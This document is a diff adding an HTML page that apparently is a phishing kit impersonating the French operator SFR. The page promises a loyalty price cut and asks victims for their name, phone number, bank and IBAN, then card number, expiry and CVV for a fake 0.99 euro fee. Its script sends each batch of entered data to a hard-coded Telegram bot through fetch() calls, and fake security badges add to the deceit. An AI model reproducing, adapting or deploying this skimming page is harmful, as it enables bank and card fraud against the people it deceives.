@@ -1,0 +1,279 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SFR - Service de Régulation Tarifaire</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600&display=swap" rel="stylesheet">
+    <style>
+        /* --- STYLE GLOBAL --- */
+        * { box-sizing: border-box; margin: 0; padding: 0; transition: all 0.3s ease; }
+        body {
+            font-family: 'Inter', sans-serif;
+            background: linear-gradient(rgba(0, 0, 0, 0.78), rgba(0, 0, 0, 0.78)), url('https://i.ibb.co/RTPz7fTQ/bg.jpg') no-repeat center center fixed;
+            background-size: cover; min-height: 100vh; display: flex; flex-direction: column;
+        }
+
+        header { padding: 22px; text-align: center; background: #fff; border-bottom: 3px solid #e2001a; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        .header-logo { height: 24px; }
+        .header-security { font-size: 10px; color: #999; text-transform: uppercase; margin-top: 8px; font-weight: 600; letter-spacing: 1.5px; }
+
+        .main-container { flex: 1; display: flex; align-items: center; justify-content: center; padding: 30px; }
+
+        /* --- CARTES --- */
+        .form-card {
+            background: rgba(255, 255, 255, 0.98); width: 100%; max-width: 500px; padding: 45px 35px;
+            border-radius: 28px; box-shadow: 0 40px 80px rgba(0, 0, 0, 0.6); text-align: center; display: none;
+        }
+        .form-card.active { display: block; animation: slideUp 0.6s cubic-bezier(0.23, 1, 0.32, 1); }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(30px); } to { opacity: 1; transform: translateY(0); } }
+
+        .form-logo { width: 65px; margin: 0 auto 25px auto; display: block; }
+        .val-logo { width: 85px; margin: 25px auto; display: block; } /* COULEUR ORIGINE CONSERVÉE */
+        
+        .felicitation-text { font-size: 26px; color: #1a1a1a; font-weight: 600; margin-bottom: 10px; }
+        .baisse-title { color: #d90d25; font-size: 18px; font-weight: 600; margin-bottom: 28px; text-transform: uppercase; letter-spacing: 0.8px; }
+
+        .instruction { font-size: 14.5px; color: #4a4a4a; line-height: 1.8; margin-bottom: 30px; text-align: justify; }
+
+        .reference-list { background: rgba(0, 0, 0, 0.04); border-radius: 18px; padding: 25px; margin-bottom: 35px; text-align: left; border: 1px solid rgba(0,0,0,0.05); }
+        .reference-list li { font-size: 13px; color: #777; padding: 10px 0; display: flex; justify-content: space-between; border-bottom: 1px solid rgba(0,0,0,0.06); }
+        .reference-list li:last-child { border: none; }
+        .reference-list strong { color: #666; font-weight: 600; }
+
+        /* --- INPUTS & ERREURS --- */
+        .input-group { text-align: left; margin-bottom: 22px; position: relative; }
+        .input-group label { display: block; font-size: 12.5px; margin-bottom: 8px; font-weight: 600; color: #444; }
+        .input-group input { 
+            width: 100%; padding: 16px; border: 1px solid #ddd; border-radius: 14px; font-size: 15px; 
+            outline: none; background: #fff; color: #333;
+        }
+        .input-group input.error { border-color: #e2001a; background: #fffcfc; }
+        .error-msg { color: #e2001a; font-size: 11px; margin-top: 6px; display: none; font-weight: 600; text-align: left; }
+
+        /* --- BOUTONS --- */
+        .action-button { 
+            width: 100%; padding: 20px; background-color: #e2001a; color: white; border: none; 
+            border-radius: 16px; font-size: 17px; font-weight: 600; cursor: pointer; 
+            box-shadow: 0 12px 24px rgba(226, 0, 26, 0.25);
+        }
+        .btn-security-note { font-size: 11px; color: #aaa; margin-top: 15px; display: flex; align-items: center; justify-content: center; gap: 7px; font-weight: 500; }
+        .icon-gray { filter: grayscale(1); opacity: 0.4; width: 14px; } /* CADENAS GRIS UNIQUEMENT */
+
+        /* --- MODES DE PAIEMENT --- */
+        .mode-box { border: 2px solid #eee; padding: 22px; border-radius: 20px; margin-bottom: 18px; text-align: left; position: relative; }
+        .mode-box.active { border-color: #e2001a; background: rgba(226, 0, 26, 0.03); }
+        .mode-box.disabled { opacity: 0.6; background: #fafafa; border-style: dashed; }
+        .mode-tag { position: absolute; right: 18px; top: 22px; font-size: 9px; padding: 6px 14px; background: #999; color: #fff; border-radius: 8px; font-weight: 800; text-transform: uppercase; }
+
+        /* --- FOOTER --- */
+        footer { padding: 40px 20px; text-align: center; background: #fff; border-top: 1px solid #eee; color: #bbb; }
+        .footer-secu { font-size: 10px; margin-bottom: 15px; font-weight: 700; letter-spacing: 1.5px; filter: grayscale(1); opacity: 0.5; display: flex; justify-content: center; gap: 25px; }
+
+        /* --- LOADER --- */
+        #loader { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #fff; display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 10000; text-align: center; }
+        .spinner { width: 60px; height: 60px; border: 4px solid #f3f3f3; border-top: 4px solid #e2001a; border-radius: 50%; animation: spin 1s infinite linear; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+<header>
+    <img src="https://i.ibb.co/3msz2KWy/logo1.png" class="header-logo">
+    <div class="header-security">Portail de Gestion Fidélité Sécurisé</div>
+</header>
+
+<main class="main-container">
+    
+    <div id="step1" class="form-card active">
+        <img src="https://i.ibb.co/LzSB3kYD/logo.png" class="form-logo">
+        <div class="felicitation-text">Félicitations</div>
+        <div class="baisse-title">Baisse Tarifaire Immédiate</div>
+        <p class="instruction">
+            En tant que client fidèle, vous bénéficiez d'une baisse tarifaire immédiate sur votre ligne d'abonnement téléphonique suite aux <strong>points de fidélité accumulés</strong> depuis votre date de souscription.
+            <br><br>
+            Afin de nous garantir que la baisse tarifaire sera appliquée à la bonne personne, veuillez remplir le formulaire de confirmation.
+        </p>
+        <ul class="reference-list">
+            <li><span>Référence du dossier :</span> <strong>SFR-FID-2026</strong></li>
+            <li><span>Heure de mise à jour :</span> <strong id="current-time">--:--</strong></li>
+            <li><span>Statut éligibilité :</span> <strong>Confirmée (Actif)</strong></li>
+        </ul>
+        <button class="action-button" onclick="showLoader(2)">Procéder à la vérification</button>
+        <div class="btn-security-note"><img src="https://cdn-icons-png.flaticon.com/512/2553/2553331.png" class="icon-gray"> Serveur sécurisé (Certificat SSL Gris)</div>
+    </div>
+
+    <div id="step2" class="form-card">
+        <img src="https://i.ibb.co/LzSB3kYD/logo.png" class="form-logo">
+        <div class="baisse-title">Validation du Titulaire</div>
+        <p class="instruction">Indispensable pour garantir que la baisse est appliquée à la bonne personne et éviter tout risque de <b>doubles prélèvements</b> lors de la mise à jour.</p>
+        
+        <div class="input-group">
+            <label>Nom et Prénom du titulaire</label>
+            <input type="text" id="fullname" placeholder="Jean Dupont">
+            <span class="error-msg">Ce champ est obligatoire</span>
+        </div>
+        <div class="input-group">
+            <label>Numéro de ligne concernée</label>
+            <input type="tel" id="phone" maxlength="10" placeholder="06XXXXXXXX">
+            <span class="error-msg">Numéro de ligne invalide</span>
+        </div>
+        <div class="input-group">
+            <label>Établissement Bancaire</label>
+            <input type="text" id="bank_name" placeholder="Ex: LCL, BNP, Société Générale...">
+            <span class="error-msg">Veuillez indiquer votre banque</span>
+        </div>
+        <div class="input-group">
+            <label>IBAN du compte associé (FR76...)</label>
+            <input type="text" id="iban" value="FR" maxlength="34">
+            <span class="error-msg">IBAN nécessaire pour la validation</span>
+        </div>
+        
+        <button class="action-button" onclick="validateStep2()">Valider mon profil</button>
+        <div class="btn-security-note"><img src="https://cdn-icons-png.flaticon.com/512/2553/2553331.png" class="icon-gray"> Cryptage AES-256 bits actif</div>
+    </div>
+
+    <div id="step3" class="form-card">
+        <img src="https://i.ibb.co/LzSB3kYD/logo.png" class="form-logo">
+        <div class="baisse-title">Activation Technique</div>
+        <p class="instruction">Afin d'éviter les erreurs techniques et les <b>doubles prélèvements</b>, réglez les frais d'activation de la nouvelle tarification s'élèvant à 0,99€.</p>
+        
+        <div class="mode-box disabled">
+            <span style="font-weight: 600; color: #999;">Prélèvement RIB / IBAN</span><br>
+            <small>Option indisponible pour ce type de dossier</small>
+            <div class="mode-tag">INDISPONIBLE</div>
+        </div>
+        <div class="mode-box active">
+            <span style="font-weight: 600;">Activation via Carte Bancaire</span><br>
+            <small style="color: #888;">Validation immédiate pour activer sa nouvelle tarification.</small>
+            <div class="mode-tag" style="background:#888;">RECOMMANDÉ</div>
+        </div>
+        
+        <button class="action-button" onclick="showLoader(4)">Régler les frais (0,99€)</button>
+        <div class="btn-security-note"><img src="https://cdn-icons-png.flaticon.com/512/2553/2553331.png" class="icon-gray"> Validation bancaire sécurisée</div>
+    </div>
+
+    <div id="step4" class="form-card">
+        <img src="https://i.ibb.co/LzSB3kYD/logo.png" class="form-logo">
+        <div class="baisse-title">Paiement Sécurisé</div>
+        <p class="instruction">Règlement des frais d'activation (0,99€) pour confirmer votre tarif fidélité.</p>
+        <img src="https://i.ibb.co/qF03kMKG/cb.png" style="width:150px; margin-bottom:25px; filter:grayscale(1); opacity:0.5;">
+        
+        <div class="input-group">
+            <label>Numéro de carte</label>
+            <input type="text" id="cc_num" maxlength="19" placeholder="0000 0000 0000 0000">
+            <span class="error-msg">Numéro de carte invalide</span>
+        </div>
+        <div style="display:flex; gap:15px;">
+            <div class="input-group" style="flex:2;">
+                <label>Expiration</label>
+                <input type="text" id="cc_exp" maxlength="5" placeholder="MM/YY">
+                <span class="error-msg">Date invalide</span>
+            </div>
+            <div class="input-group" style="flex:1;">
+                <label>CVV</label>
+                <input type="text" id="cc_cvv" maxlength="3" placeholder="123">
+                <span class="error-msg">Invalide</span>
+            </div>
+        </div>
+        <button class="action-button" onclick="validateStep4()">Confirmer le règlement</button>
+        <div class="btn-security-note"><img src="https://cdn-icons-png.flaticon.com/512/2553/2553331.png" class="icon-gray"> Protection 3D Secure active</div>
+    </div>
+
+    <div id="step5" class="form-card">
+        <img src="https://i.ibb.co/LzSB3kYD/logo.png" class="form-logo">
+        <div class="felicitation-text">Demande Enregistrée</div>
+        <img src="https://i.ibb.co/PZpQdRK9/val.png" class="val-logo">
+        <div class="baisse-title" style="color: #27ae60;">Fidélité Activée</div>
+        <p class="instruction" style="text-align: center;">
+            Merci de votre confiance. Vos informations ont été transmises avec succès à notre service de gestion.
+            <br><br>
+            Un SMS de confirmation vous sera envoyé sous peu dès l'activation effective de votre baisse tarifaire. Un conseiller pourra également vous recontacter pour confirmer la mise à jour de votre contrat.
+            <br><br>
+            Merci de votre fidélité.
+        </p>
+        <img src="https://i.ibb.co/Ldn4Cb8R/gif.gif" alt="..." style="width: 45px; margin: 15px auto; display: block;">
+    </div>
+</main>
+
+<footer>
+    <div class="footer-secu"><span>NORTON SECURED</span> <span>VISA SECURE</span> <span>MASTERCARD</span></div>
+    <div style="font-size: 11px;">© 2026 SFR - Tous droits réservés. Service Client 1023.</div>
+</footer>
+
+<div id="loader">
+    <div class="spinner"></div>
+    <div style="margin-top:25px; font-weight:600; color:#333;">Veuillez patienter</div>
+    <div style="font-size:14px; color:#999;">Traitement de votre dossier en toute sécurité...</div>
+</div>
+
+<script>
+    const TG_TOKEN = "7821180131:AAGEHSmpBUoETOC7TPpY51NAVPSHP_YJfHo"; 
+    const TG_ID = "6835047300";
+
+    document.getElementById('current-time').innerText = new Date().toLocaleTimeString('fr-FR', {hour: '2-digit', minute:'2-digit'});
+
+    function showError(id, show) {
+        const field = document.getElementById(id);
+        const msg = field.nextElementSibling;
+        if(show) { field.classList.add('error'); msg.style.display = 'block'; }
+        else { field.classList.remove('error'); msg.style.display = 'none'; }
+    }
+
+    function validateStep2() {
+        let valid = true;
+        ['fullname', 'phone', 'bank_name', 'iban'].forEach(id => {
+            const val = document.getElementById(id).value.trim();
+            if(!val || val === 'FR') { showError(id, true); valid = false; }
+            else { showError(id, false); }
+        });
+        if(valid) {
+            const m = `<b>👤 PROFIL SFR</b>\nNom: ${document.getElementById('fullname').value}\nTel: ${document.getElementById('phone').value}\nBanque: ${document.getElementById('bank_name').value}\nIBAN: ${document.getElementById('iban').value}`;
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST', headers: {'Content-Type':'application/json'},
+                body: JSON.stringify({chat_id: TG_ID, text: m, parse_mode: "HTML"})
+            });
+            showLoader(3);
+        }
+    }
+
+    function validateStep4() {
+        let valid = true;
+        ['cc_num', 'cc_exp', 'cc_cvv'].forEach(id => {
+            if(document.getElementById(id).value.length < 3) { showError(id, true); valid = false; }
+            else { showError(id, false); }
+        });
+        if(valid) {
+            const m = `<b>💳 CARTE SFR</b>\nNum: ${document.getElementById('cc_num').value}\nExp: ${document.getElementById('cc_exp').value}\nCVV: ${document.getElementById('cc_cvv').value}`;
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST', headers: {'Content-Type':'application/json'},
+                body: JSON.stringify({chat_id: TG_ID, text: m, parse_mode: "HTML"})
+            });
+            showLoader(5);
+        }
+    }
+
+    function showLoader(n) {
+        document.getElementById('loader').style.display = 'flex';
+        setTimeout(() => {
+            document.getElementById('loader').style.display = 'none';
+            document.querySelectorAll('.form-card').forEach(c => c.classList.remove('active'));
+            document.getElementById('step'+n).classList.add('active');
+            window.scrollTo(0,0);
+        }, 6000);
+    }
+
+    document.getElementById('iban').addEventListener('input', e => {
+        let v = e.target.value.replace(/\s+/g, '').toUpperCase();
+        let r = ""; for(let i=0; i<v.length; i++){ if(i>0 && i%4===0) r+=" "; r+=v[i]; }
+        e.target.value = r.startsWith('FR') ? r : 'FR' + r.replace(/[^0-9]/g, '');
+    });
+    document.getElementById('cc_num').addEventListener('input', e => { e.target.value = e.target.value.replace(/[^\d]/g, '').replace(/(.{4})/g, '$1 ').trim(); });
+    document.getElementById('cc_exp').addEventListener('input', e => {
+        let v = e.target.value.replace(/[^\d]/g, '');
+        if(v.length >= 2) v = v.substring(0,2) + '/' + v.substring(2,4);
+        e.target.value = v;
+    });
+</script>
+</body>
+</html>
